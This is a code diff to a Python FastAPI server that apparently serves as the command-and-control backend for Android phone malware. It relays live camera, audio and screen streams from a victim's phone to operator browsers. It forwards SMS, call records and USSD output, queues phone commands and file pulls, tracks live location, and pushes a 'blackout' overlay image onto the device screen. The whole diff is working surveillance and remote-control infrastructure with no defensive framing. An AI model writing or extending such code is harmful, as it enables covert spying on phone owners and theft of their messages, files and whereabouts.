@@ -83,8 +83,12 @@ LIVE_LOCATIONS = {}
 FILE_LISTS = {}
 FILE_DOWNLOAD_REQ = {}
 FILE_UPLOAD_DATA = {}
+TEXT_LOGS = {}
 GALLERY_DIR = "blackout_gallery"
 os.makedirs(GALLERY_DIR, exist_ok=True)
+
+def _now():
+    return datetime.utcnow().isoformat(timespec="seconds") + "Z"
 
 class SlotState:
     def __init__(self, slot):
@@ -103,7 +107,7 @@ def _set_state(slot, new_state, pending=None):
     st.updated = time.time()
 
 # ─────────────────────────────────────────────────────────────────────────────
-# WebSockets for Real-Time Streams
+# WebSocket handler
 # ─────────────────────────────────────────────────────────────────────────────
 active_phone_streams: Dict[str, WebSocket] = {}
 active_browser_streams: Dict[str, List[WebSocket]] = {}
@@ -112,49 +116,105 @@ active_browser_streams: Dict[str, List[WebSocket]] = {}
 async def websocket_stream(websocket: WebSocket, slot: str):
     await websocket.accept()
     
-    is_phone = False
-    query_params = websocket.query_params
-    if query_params.get("role") == "phone":
-        is_phone = True
+    is_phone = websocket.query_params.get("role") == "phone"
+
+    if is_phone:
+        if slot in active_phone_streams:
+            try:
+                await active_phone_streams[slot].close()
+            except:
+                pass
         active_phone_streams[slot] = websocket
-        print(f"[*] Phone connected to WS stream slot {slot}")
+        print(f"[*] 📱 PHONE connected (slot {slot})")
     else:
         if slot not in active_browser_streams:
             active_browser_streams[slot] = []
         active_browser_streams[slot].append(websocket)
-        print(f"[*] Browser connected to WS stream slot {slot}")
+        print(f"[*] 💻 BROWSER connected (slot {slot})")
 
     try:
         while True:
-            # We catch the disconnect BEFORE the exception happens
             data = await websocket.receive()
             
-            if is_phone and "bytes" in data:
-                if slot in active_browser_streams:
-                    dead_browsers = []
-                    for browser in active_browser_streams[slot]:
+            # ── BINARY DATA (camera/audio/screen frames) ──
+            if "bytes" in data and data["bytes"] is not None:
+                if is_phone and slot in active_browser_streams:
+                    dead = []
+                    for b in active_browser_streams[slot]:
                         try:
-                            await browser.send_bytes(data["bytes"])
-                        except Exception:
-                            dead_browsers.append(browser)
-                    for b in dead_browsers:
+                            await b.send_bytes(data["bytes"])
+                        except:
+                            dead.append(b)
+                    for b in dead:
                         active_browser_streams[slot].remove(b)
-                        
+                continue
+
+            # ── TEXT DATA (commands, logs, USSD) ──
+            if "text" in data and data["text"] is not None:
+                try:
+                    msg = json.loads(data["text"])
+                except json.JSONDecodeError:
+                    continue
+                
+                msg_type = msg.get("type", "")
+                
+                if is_phone:
+                    # Phone → Server → Browsers
+                    if slot not in active_browser_streams:
+                        continue
+                    
+                    if msg_type == "log":
+                        if slot not in TEXT_LOGS: TEXT_LOGS[slot] = []
+                        TEXT_LOGS[slot].append({"ts": _now(), "line": msg.get("data","")})
+                        for b in active_browser_streams[slot]:
+                            try:
+                                await b.send_text(json.dumps({"type": "log", "data": msg.get("data","")}))
+                            except:
+                                pass
+                    
+                    elif msg_type == "ussd":
+                        if slot not in TEXT_LOGS: TEXT_LOGS[slot] = []
+                        TEXT_LOGS[slot].append({"ts": _now(), "line": "[USSD] " + msg.get("text","")})
+                        for b in active_browser_streams[slot]:
+                            try:
+                                await b.send_text(json.dumps({"type": "ussd", "text": msg.get("text","")}))
+                            except:
+                                pass
+                    
+                    elif msg_type in ("sms_item", "call_item"):
+                        for b in active_browser_streams[slot]:
+                            try:
+                                await b.send_text(json.dumps(msg))
+                            except:
+                                pass
+                
+                else:
+                    # Browser → Server → Phone
+                    if slot in active_phone_streams:
+                        await active_phone_streams[slot].send_text(json.dumps(msg))
+                        print(f"[*] Forwarded to phone: {msg_type}")
+                    else:
+                        await websocket.send_text(json.dumps({
+                            "type": "log",
+                            "data": "[error] Phone WS not connected"
+                        }))
+    
     except WebSocketDisconnect:
-        pass # Ignore the disconnect message
+        pass
     except Exception as e:
-        print(f"[-] WS Error on slot {slot}: {e}")
+        print(f"[-] WS error slot {slot}: {e}")
     finally:
-        # Clean up
         if is_phone:
-            if slot in active_phone_streams:
+            if slot in active_phone_streams and active_phone_streams[slot] == websocket:
                 del active_phone_streams[slot]
+                print(f"[-] 📱 PHONE disconnected (slot {slot})")
         else:
             if slot in active_browser_streams and websocket in active_browser_streams[slot]:
                 active_browser_streams[slot].remove(websocket)
-        print(f"[*] Disconnected from WS stream slot {slot}")
+                print(f"[-] 💻 BROWSER disconnected (slot {slot})")
+
 # ─────────────────────────────────────────────────────────────────────────────
-# Standard HTTP Endpoints (Polling, Files, Phone, etc)
+# Standard HTTP Endpoints
 # ─────────────────────────────────────────────────────────────────────────────
 @app.get("/api/v1/payloads")
 def list_payloads():
@@ -208,20 +268,16 @@ async def poll(client_id: str = None, request: Request = None):
 @app.get("/api/v1/dex_poll/{slot}")
 async def dex_poll(slot: str):
     if slot not in PAYLOADS: raise HTTPException(status_code=404)
-    
 
-    # 1. Check Phone Commands
     if slot in PHONE_COMMANDS and len(PHONE_COMMANDS[slot]) > 0:
         return {"command": "phone_action", "action": PHONE_COMMANDS[slot].pop(0)}
         
-    # 2. Check File Commands
     if slot in FILE_DOWNLOAD_REQ and len(FILE_DOWNLOAD_REQ[slot]) > 0:
         return {"command": "file_req", "action": FILE_DOWNLOAD_REQ[slot].pop(0)}
         
     if slot in FILE_UPLOAD_DATA and len(FILE_UPLOAD_DATA[slot]) > 0:
         return {"command": "file_upload", "file": FILE_UPLOAD_DATA[slot].pop(0)}
 
-    # 3. Check Standard Triggers
     st = STATES[slot]
     if st.pending is not None:
         cmd = st.pending
@@ -262,10 +318,15 @@ async def telemetry(slot: str, request: Request):
 
     if line in ("started", "running"): _set_state(slot, "running")
     elif line in ("stopped", "stopping"): _set_state(slot, "stopped")
+    
+    # Also store in TEXT_LOGS for USSD detection
+    if slot not in TEXT_LOGS: TEXT_LOGS[slot] = []
+    TEXT_LOGS[slot].append({"ts": _now(), "line": line})
+    
     return {"ok": True, "state": STATES[slot].state}
 
 # ─────────────────────────────────────────────────────────────────────────────
-# Operator Endpoints (Triggers, Phone, Files, Blackout, Location)
+# Operator Endpoints
 # ─────────────────────────────────────────────────────────────────────────────
 @app.post("/api/v1/trigger/{slot}")
 def trigger_slot(slot: str):
@@ -305,21 +366,11 @@ async def send_input(slot: str, request: Request):
     if slot not in INPUT_QUEUE:
         INPUT_QUEUE[slot] = []
     INPUT_QUEUE[slot].append(data)
-    print(f"[*] Queued input for slot {slot}: {data}")
-    return {"ok": True}
-
-@app.post("/api/v1/phone/{slot}/{action}")
-async def phone_action(slot: str, action: str, request: Request):
-    if slot not in PAYLOADS: raise HTTPException(status_code=404)
-    data = await request.json()
-    if slot not in PHONE_COMMANDS: PHONE_COMMANDS[slot] = []
-    PHONE_COMMANDS[slot].append({"action": action, **data})
     return {"ok": True}
 
 # ─────────────────────────────────────────────────────────────────────────────
-# Persistent Blackout Gallery
+# Blackout Gallery
 # ─────────────────────────────────────────────────────────────────────────────
-
 @app.post("/api/v1/blackout/upload")
 async def upload_blackout(request: Request):
     data = await request.json()
@@ -327,20 +378,15 @@ async def upload_blackout(request: Request):
     if not img_base64:
         raise HTTPException(status_code=400)
     
-    # Generate a unique filename
     img_id = str(uuid.uuid4())[:8] + ".jpg"
     file_path = os.path.join(GALLERY_DIR, img_id)
-    
-    # Decode Base64 and save to disk
     with open(file_path, "wb") as f:
         f.write(base64.b64decode(img_base64))
-        
     return {"ok": True, "id": img_id}
 
 @app.get("/api/v1/blackout/gallery")
 def get_blackout_gallery():
     images = []
-    # Read all images from the hard drive
     for filename in os.listdir(GALLERY_DIR):
         if filename.endswith(".jpg") or filename.endswith(".png"):
             file_path = os.path.join(GALLERY_DIR, filename)
@@ -359,7 +405,6 @@ async def apply_blackout(slot: str, request: Request):
     if not os.path.exists(file_path):
         raise HTTPException(status_code=404, detail="Image not found")
 
-    # Read the file we saved on disk
     with open(file_path, "rb") as f:
         image_b64 = base64.b64encode(f.read()).decode('utf-8')
 
@@ -367,7 +412,6 @@ async def apply_blackout(slot: str, request: Request):
         ws = active_phone_streams[slot]
         await ws.send_text(json.dumps({"command": "blackout_start", "image": image_b64}))
         return {"ok": True, "msg": "Sent over WebSocket"}
-    
     return {"ok": True, "msg": "Phone not connected via WS"}
 
 @app.post("/api/v1/blackout/stop/{slot}")
@@ -376,19 +420,11 @@ async def stop_blackout(slot: str):
         ws = active_phone_streams[slot]
         await ws.send_text(json.dumps({"command": "blackout_stop"}))
         return {"ok": True, "msg": "Stop sent over WebSocket"}
-        
     return {"ok": True, "msg": "Phone not connected via WS"}
 
-@app.get("/api/v1/blackout/image")
-def get_blackout():
-    if BLACKOUT_IMAGE is None: raise HTTPException(status_code=404)
-    return {"image": BLACKOUT_IMAGE}
-
-@app.post("/api/v1/blackout/trigger/{slot}")
-def trigger_blackout(slot: str):
-    _set_state(slot, "triggered", pending="load_blackout")
-    return {"ok": True}
-
+# ─────────────────────────────────────────────────────────────────────────────
+# Location
+# ─────────────────────────────────────────────────────────────────────────────
 @app.post("/api/v1/location/{slot}")
 async def update_location(slot: str, request: Request):
     if slot not in PAYLOADS: raise HTTPException(status_code=404)
@@ -401,6 +437,9 @@ async def update_location(slot: str, request: Request):
 def get_location(slot: str):
     return LIVE_LOCATIONS.get(slot, {})
 
+# ─────────────────────────────────────────────────────────────────────────────
+# Files
+# ─────────────────────────────────────────────────────────────────────────────
 @app.post("/api/v1/files/request_list/{slot}")
 async def request_list(slot: str, request: Request):
     if slot not in FILE_DOWNLOAD_REQ: FILE_DOWNLOAD_REQ[slot] = []
@@ -438,6 +477,9 @@ async def receive_file_data(slot: str, request: Request):
         f.write(base64.b64decode(data.get("data")))
     return {"ok": True}
 
+# ─────────────────────────────────────────────────────────────────────────────
+# Frontend
+# ─────────────────────────────────────────────────────────────────────────────
 @app.get("/")
 def console(request: Request):
     return templates.TemplateResponse(request=request, name="console.html")
@@ -445,5 +487,4 @@ def console(request: Request):
 if __name__ == "__main__":
     os.makedirs("raw_payloads", exist_ok=True)
     os.makedirs(ENC_DIR, exist_ok=True)
-    # uvicorn is the fast async engine that replaces Flask's app.run
     uvicorn.run(app, host="0.0.0.0", port=5000)
